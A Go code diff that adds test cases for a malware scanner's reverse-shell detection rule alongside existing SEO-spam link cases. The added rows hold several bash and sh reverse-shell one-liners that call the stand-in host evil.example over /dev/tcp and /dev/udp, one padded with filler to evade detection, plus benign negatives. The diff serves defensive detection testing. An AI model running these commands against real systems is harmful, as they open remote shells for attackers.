@@ -117,5 +117,13 @@ func rulePrecisionCases() []precisionCase {
 		{"footer brand", "spam_seo_link_injection", "", ".html", `<a href="https://spam.example/">INDOSLOTO</a>`, true},
 		{"footer slot brand", "spam_seo_link_injection", "", ".html", `<a href="https://spam.example/">SLOT GACOR</a>`, true},
 		{"footer slot on a gambling address", "spam_seo_link_injection", "", ".html", `<a href="https://poker.example/">SLOT</a>`, true},
+		// Shells attached to a network device.
+		{"no space and a host name", "revshell_bash_tcp", "revshell_bash_tcp", ".sh", "#!/bin/bash\nbash -i >&/dev/tcp/evil.example/443 0>&1\n", true},
+		{"sh and a host name", "revshell_bash_tcp", "revshell_bash_tcp", ".sh", "#!/bin/sh\nsh -i >& /dev/tcp/evil.example/443 0>&1\n", true},
+		{"reordered redirect", "revshell_bash_tcp", "revshell_bash_tcp", ".sh", "/bin/bash --norc -i 2>&1 > /dev/udp/evil.example/53 0<&1\n", true},
+		{"descriptor fed to a shell", "revshell_bash_tcp", "revshell_bash_tcp", ".sh", "0<&196;exec 196<>/dev/tcp/evil.example/443\n# " + strings.Repeat("filler ", 200) + "\nsh <&196 >&196 2>&196\n", true},
+		{"descriptor read as commands", "revshell_bash_tcp", "revshell_bash_tcp", ".sh", "exec 5<>/dev/tcp/evil.example/443; cat <&5 | while read line; do $line 2>&5 >&5; done\n", true},
+		{"health check", "revshell_bash_tcp", "revshell_bash_tcp", ".sh", "#!/bin/bash\nexec 3<>/dev/tcp/localhost/8080\necho -e 'GET /health HTTP/1.1\\r\\n' >&3\nwhile read -r line; do echo \"$line\"; done <&3\n", false},
+		{"port wait", "revshell_bash_tcp", "revshell_bash_tcp", ".sh", "#!/bin/bash\nuntil (echo > /dev/tcp/db.example/3306) 2>/dev/null; do sleep 1; done\n", false},
 	}
 }
